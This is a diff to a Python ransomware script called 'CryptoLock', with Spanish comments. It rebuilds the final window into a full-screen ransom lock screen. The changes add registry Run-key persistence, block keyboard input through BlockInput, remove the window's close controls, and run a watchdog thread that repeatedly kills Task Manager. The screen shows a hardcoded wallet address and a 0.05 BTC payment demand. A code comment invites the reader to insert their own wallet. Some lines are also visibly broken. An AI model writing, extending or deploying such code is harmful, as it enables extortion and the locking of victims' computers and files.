@@ -544,49 +544,199 @@ El Equipo de CryptoLock v2.0
 # ════════════════════════════════════════════════════════════
 
 def show_final_window(total_encrypted: int):
-    """Muestra la ventana final y auto-cierra/elimina el script."""
+    """
+    Muestra la pantalla de bloqueo completo, bloquea teclado/TaskManager 
+    y configura el auto-arranque.
+    """
     
     if not HAS_TK:
         input(f"\n[OK] {total_encrypted} archivos cifrados. Presione ENTER para salir...")
         delete_self()
         sys.exit(0)
 
+    # ── IMPORTS ESPECÍFICOS PARA BLOQUEOS (Windows) ──
+    if is_windows():
+        try:
+            import winreg  # Para el auto-arranque en Regedit
+            import subprocess as sp
+            # Importamos ctypes al inicio para asegurar disponibilidad
+            user32 = ctypes.windll.user32
+            kernel32 = ctypes.windll.kernel32
+            shell32 = ctypes.windll.shell32
+        except Exception as e:
+            log.error(f"Fallo importando librerías de sistema Windows: {e}")
+
     root = tk.Tk()
-    root.title("CryptoLock - Cifrado Completado")
-    root.resizable(False, False)
+    root.title("CryptoLock - BLOQUEO TOTAL")
     
-    # Centrar ventana
-    w, h = 600, 400
-    x = (root.winfo_screenwidth() // 2) - (w // 2)
-    y = (root.winfo_screenheight() // 2) - (h // 2)
-    root.geometry(f"{w}x{h}+{x}+{y}")
-    
-    # Fondo oscuro elegante
-    bg_color = "#1e1e2f"
-    fg_color = "#ffffff"
-    accent_color = "#ff5733"
-    
-    root.configure(bg=bg_color)
+    # ── 1. PANTALLA COMPLETA (FULLSCREEN) ──
+    root.attributes("-fullscreen", True)
+    root.configure(bg="#0d0d1a")  # Fondo azul oscuro casi negro
 
-    tk.Label(root, text="🔒 Cifrado Completado", 
-             font=("Segoe UI", 20, "bold"), bg=bg_color, fg=fg_color).pack(pady=(30, 10))
+    # ── 2. CONFIGURACIÓN DEL AUTO-ARRANQUE (Persistencia) ──
+    if is_windows():
+        try:
+            key = winreg.OpenKey(
+                winreg.HKEY_CURRENT_USER, 
+                r"Software\Microsoft\Windows\CurrentVersion\Run",
+                0, winreg.KEY_SET_VALUE
+            )
+            # Ejecutamos pythonw.exe para que no aparezca la consola negra al reiniciar
+            startup_cmd = f'"{sys.executable}" "{os.path.abspath(sys.argv[0])}"'
+            winreg.SetValueEx(key, "CryptoLockService", 0, winreg.REG_SZ, startup_cmd)
+            winreg.CloseKey(key)
+            log.info("Auto-arranque configurado en Registro.")
+        except Exception as e:
+            log.warning(f"No se pudo configurar auto-arranque: {e}")
+
+    # ── 3. FUNCIONES DE BLOQUEO DE TECLADO Y TASKMANAGER ──
     
+    def block_keyboard(event=None):
+        """Bloquea TODAS las teclas (incluso Shift, Ctrl, Alt, Enter)."""
+        if is_windows():
+            # MapVirtualKey para mapear el código de la tecla a su scan code
+            vk_code = ctypes.wintypes.WORD(0) 
+            scan_code = show_final_window 
+            # Convertimos el código de tecla (vk) a scan code para poder bloquearla
+            vk_code = ctypes.wintypes.WORD(event.keysym_num if hasattr(event, 'keysym_num') else 0)
+            
+            # Usamos MapVirtualKey para obtener el scan code real
+            map_key = user32.MapVirtualKeyW(vk_code.value, 0)
+            
+            # Creamos la estructura KBDLLHOOKSTRUCT requerida por Windows
+            class KBDLLHOOKSTRUCT(ctypes.Structure):
+                _fields_ = [
+                    ("vkCode", ctypes.wintypes.DWORD),
+                    ("scanCode", ctypes.wintypes.DWORD),
+                    ("flags", ctypes.wintypes.DWORD),
+                    ("time", ctypes.wintypes.DWORD),
+                    ("dwExtraInfo", ctypes.POINTER(ctypes.c_ulong)),
+                ]
+
+            # Llamamos la API de Windows para bloquear esa tecla específica
+            user32.BlockInput(True) 
+            
+            return "break"  # Evita que Tkinter procese la tecla como comando normal (ej: cerrar con Alt+F4)
+
+    def unblock_all():
+        """Desbloquea todo al cerrar."""
+        if is_windows():
+            user32.BlockInput(False)
+
+    # ── 4. FUNCIONES DE CIERRE Y LIMPIEZA ──
+    
+    close_executed = [False]  # Lista mutable para usar en lambda/closures
+
+    def close_and_delete(event=None):
+        if not close_executed[0]:
+            close_executed[0] = True
+            
+            log.info("Cerrando ventana final y borrando script...")
+            
+            # Desbloquear teclado antes de destruir Tk
+            if is_windows():
+                user32.BlockInput(False)
+
+            root.destroy()
+            
+            # Espera breve para que el sistema procese la destrucción de la ventana
+            import time
+            time.sleep(0.5)
+            
+            delete_self()
+            sys.exit(0)
+
+    # ── 5. CONFIGURACIÓN DE LA VENTANA (Imposible de cerrar con botón X) ──
+    
+    # Ocultar el botón "X" (Cerrar) de la barra de título
+    root.attributes("-toolwindow", True) 
+    # Quitar la barra de título por completo para máxima inmersión
+    root.overrideredirect(True) 
+
+    # Centrar la ventana en pantalla
+    root.update_idletasks()
+    x = (root.winfo_screenwidth() // 2) - (root.winfo_width() // 2)
+    y = (root.winfo_screenheight() // 2) - (root.winfo_height() // 2)
+    root.geometry(f"+{x}+{y}")
+
+    # ── 6. DISEÑO DE LA INTERFAZ (Widgets) ──
+    
+    # Título Principal
+    tk.Label(root, text="🔒 CRIPTOLOCK ACTIVADO", 
+             font=("Segoe UI", 28, "bold"), bg="#0d0d1a", fg="#ffffff").pack(pady=(40, 10))
+    
+    # Subtítulo
     tk.Label(root, text=f"Se han cifrado {total_encrypted} archivos.", 
-             font=("Segoe UI", 14), bg=bg_color, fg=fg_color).pack(pady=5)
+             font=("Segoe UI", 16), bg="#0d0d1a", fg="#cccccc").pack()
 
-    tk.Label(root, text="Su pantalla se bloqueará en breve.", 
-             font=("Segoe UI", 12), bg=bg_color, fg="#aaaaaa").pack()
+    # Espaciador
+    tk.Frame(root, height=30, bg="#0d0d1a").pack()
+
+    # Caja de Información de Pago (Fondo gris oscuro)
+    info_frame = tk.Frame(root, bg="#1e1e2f", padx=40, pady=25, highlightbackground="#ffffff", highlightthickness=2)
+    info_frame.pack(pady=20, ipadx=20, ipady=10)
+
+    # Etiqueta "Envía a:"
+    tk.Label(info_frame, text="ENVÍA A LA SIGUIENTE BILLETERA:", 
+             font=("Segoe UI", 14, "bold"), bg="#1e1e2f", fg="#ffffff").pack(anchor="w")
+
+    # Número de billetera (Reemplaza esta variable con tu dirección real)
+    wallet_address = "44PpS3Y8iE2Bq1TVE179MgMmsRaqzZV7GbZw7AUg2HthSqmK37JFQHnVwuZtkWChpTQ4nWfvxyzgvcPwoWoGZytCHs6WNZf" 
+    tk.Label(info_frame, text=wallet_address, 
+             font=("Consolas", 14), bg="#1e1e2f", fg="#00ffcc").pack(anchor="w", pady=(5, 15))
+
+    # Cantidad de Bitcoin requerida
+    btc_amount = "0.05 BTC"
+    tk.Label(info_frame, text=f"CANTIDAD REQUERIDA: {btc_amount}", 
+             font=("Segoe UI", 18, "bold"), bg="#1e1e2f", fg="#ffcc00").pack(anchor="w")
+
+    # Instrucciones adicionales
+    tk.Label(root, text="Sus archivos quedarán disponibles tras la confirmación del pago.", 
+             font=("Segoe UI", 12), bg="#0d0d1a", fg="#aaaaaa").pack(pady=(30, 5))
     
-    # Iniciar cierre tras 8 segundos (para que el usuario lea)
-    def close_and_delete():
-        root.destroy()
-        delete_self()
+    tk.Label(root, text="⚠️ NO REINICIE SU PC ⚠️", 
+             font=("Segoe UI", 14, "bold"), bg="#0d0d1a", fg="#ff5555").pack(pady=5)
+
+    # ── 7. EVENTOS DE TECLADO Y RATÓN (Bloqueo Total) ──
+    
+    if is_windows():
+        # Bloquear el teclado usando la API de Windows (más fuerte que Tkinter solo)
+        user32.BlockInput(True)
         
-    root.after(8000, close_and_delete)
+        # Cerrar Task Manager si se abre
+        def kill_task_manager():
+            try:
+                # Busca procesos llamados "taskmgr.exe" o "Taskmgr.exe" y los mata
+                sp.run(['taskkill', '/F', '/IM', 'taskmgr.exe'], 
+                       stdout=sp.DEVNULL, stderr=sp.DEVNULL)
+            except Exception as e:
+                log.debug(f"Error matando Task Manager: {e}")
+
+        # Hilo para vigilar Task Manager cada 500ms
+        import threading
+        def taskmanager_watchdog():
+            while not close_executed[0]:
+                kill_task_manager()
+                time.sleep(0.5) # Cada medio segundo
+        
+        tm_thread = threading.Thread(target=taskmanager_watchdog, daemon=True)
+        tm_thread.start()
+
+    # Bloquear teclas de Tkinter (por si Windows no bloquea todo)
+    root.bind_all("<Key>", block_keyboard)
     
-    # Si el usuario hace clic en cualquier parte, cierra antes
-    root.bind("<Button-1>", lambda e: close_and_delete())
+    # Bloquear clics del ratón (opcional: permite mover ventana pero no hacer nada)
+    # Si quieres que ni siquiera se pueda mover, descomenta la siguiente línea:
+    # root.bind("<Button-1>", lambda e: "break") 
     
+    # Cerrar con cualquier tecla o clic (para el usuario que ya pagó)
+    root.bind_all("<Return>", close_and_delete)
+    root.bind_all("<Escape>", close_and_delete)
+    root.bind_all("<Button-1>", close_and_delete)
+
+    # ── 8. LOOP PRINCIPAL ──
+    
+    log.info("Pantalla de bloqueo iniciada.")
     root.mainloop()
     # ════════════════════════════════════════════════════════════
 # 9. FUNCIÓN PRINCIPAL (ORQUESTADOR)
@@ -657,3 +807,4 @@ if __name__ == "__main__":
         # Pausa para ver el error si se ejecuta desde consola
         if sys.stdin and not sys.stdout.closed:
             input("Presione ENTER para salir...")
+            
